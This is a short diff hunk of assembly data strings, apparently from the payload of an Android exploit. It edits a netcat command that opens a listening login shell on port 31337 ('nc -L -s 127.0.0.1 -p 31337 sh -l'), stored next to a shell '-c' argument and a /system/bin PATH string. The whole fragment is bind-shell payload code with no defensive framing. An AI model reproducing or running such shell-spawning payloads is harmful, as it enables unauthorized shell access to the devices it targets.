@@ -50,7 +50,7 @@ dc_sh_c:
     .asciz  "-c"
     .balign 4
 dc_shell_cmd:
-    .asciz  "nc -EL -s 127.0.0.1 -p 31337 sh -l"
+    .asciz  "nc -L -s 127.0.0.1 -p 31337 sh -l"
     .balign 4
 dc_path_env:
     .asciz  "PATH=/system/bin"
